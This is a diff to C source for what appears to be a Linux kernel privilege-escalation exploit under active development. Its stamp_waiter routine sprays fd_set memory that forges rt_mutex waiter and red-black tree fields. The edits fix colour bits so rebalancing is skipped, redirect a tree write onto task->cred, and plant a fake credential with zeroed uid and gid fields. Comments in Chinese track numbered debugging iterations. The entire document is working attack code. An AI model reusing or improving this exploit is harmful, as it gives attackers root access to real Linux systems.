@@ -1614,7 +1614,7 @@ static void stamp_waiter(void)
         if (!target) { free(fs); return; }
         if (getenv("G12_FX3_CHILD")) child = (uint64_t)strtoull(getenv("G12_FX3_CHILD"), NULL, 0);
         /* 组布局：in@fs+0 / out@fs+0x08 / exp@fs+0x10 ⇒ bits+0x08 = out[0], bits+0x10 = exp[0] */
-        *(uint64_t *)(fs + 0x08) = (target - 8ULL) | 1ULL;   /* __rb_parent_color：parent=target-8, RED */
+        *(uint64_t *)(fs + 0x08) = (target - 8ULL);          /* __rb_parent_color：parent=target-8, RED(bit0=0) */
         *(uint64_t *)(fs + 0x10) = child;                    /* rb_right（0 ⇒ NULL 写；非 0 ⇒ 写该指针） */
         /* bits+0x18(rb_left) = res_in = in 位图 & ready；in 全 0 ⇒ rb_left = 0 ✓
          * bits+0x20/0x28 = res_out/res_ex，同样为 0 ✓（只碰 pi_tree 前半，pi 不参与本次链路）
@@ -1646,7 +1646,7 @@ static void stamp_waiter(void)
         if (!fs || !g_task) { free(fs); return; }
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         /* waiter->tree：parent = (task->cred - 8)|RED，right = fake cred，left = 0 */
-        *(uint64_t *)(fs + 0x08) = ((uint64_t)g_task + 0x7f8ULL - 8ULL) | 1ULL;
+        *(uint64_t *)(fs + 0x08) = ((uint64_t)g_task + 0x7f8ULL - 8ULL);   /* RED（低比特 0）*/
         *(uint64_t *)(fs + 0x10) = cred;
         *(uint64_t *)(fs + 0x18) = 0;
         /* pi_tree 全 0（同时充当 cred 的 usage/uid/gid/suid/sgid/euid/egid/fsuid/fsgid = 0） */
@@ -1692,7 +1692,7 @@ static void stamp_waiter(void)
         if (!fs || !target || !g_task) { free(fs); return; }
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         /* ---- waiter->tree（bits+0x08 = waiter+0x00）---- */
-        *(uint64_t *)(fs + 0x08) = (target - 8) | 1;   /* __rb_parent_color: parent=target-8, RED ⇒ 跳过再平衡 */
+        *(uint64_t *)(fs + 0x08) = (target - 8);       /* ★A306: __rb_is_black(pc) = pc&1，1=黑！让它=RED(0) 才跳过 ____rb_erase_color */
         *(uint64_t *)(fs + 0x10) = 0;                  /* rb_right  = 0（child==NULL 的干净路径） */
         *(uint64_t *)(fs + 0x18) = 0;                  /* rb_left   = 0 */
         /* ---- waiter->pi_tree 清空 ---- */
@@ -1706,8 +1706,15 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x50) = 0;                  /* wait_lock = 0（同时是 waiter->deadline = 0） */
         *(uint64_t *)(fs + 0x58) = 0;
         *(uint64_t *)(fs + 0x60) = 0;                  /* waiters.rb_root.rb_node = 0 */
-        *(uint64_t *)(fs + 0x68) = getenv("G12_FX1_L0") ? 0 : waiter;   /* ★A290: L0=1 ⇒ leftmost=0（top_waiter=NULL，不触发 BUG_ON） */
-        *(uint64_t *)(fs + 0x70) = 0;                  /* ★owner = 0 ⇒ 链在 [9] 干净退出 */
+        /* ★A305: leftmost 指向窗口内的假 waiter X = bits+0x80
+         *   X = bits+0x80 落在 res_in 区；X->lock = *(X+0x38) = *(bits+0xb8) = res_out[0x18] = fs[0x40] = lk ✓
+         *   ⇒ rt_mutex_top_waiter(假锁) 恒返回 X 且 X->lock == 假锁 ⇒ BUG_ON 永不触发 */
+        *(uint64_t *)(fs + 0x68) = getenv("G12_FX1_L0") ? 0
+                                  : (getenv("G12_FX1_X") ? (bits + 0x80) : waiter);
+        /* ★A307: owner 若为 0，链在 [8]/[9] 就返回（很多轮因此没走到 erase）；
+         * 设成 &init_task（pi_blocked_on==0）⇒ 走完 [10]-[12] 后 next_lock==NULL 干净退出 */
+        *(uint64_t *)(fs + 0x70) = getenv("G12_FX1_OWNER_REL")
+            ? (g_text + (uint64_t)strtoull(getenv("G12_FX1_OWNER_REL"), NULL, 0)) : 0;
         for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break;
         errno = 0;
         { int _rep = getenv("G12_SPRAY_REP") ? atoi(getenv("G12_SPRAY_REP")) : 3; int _k;
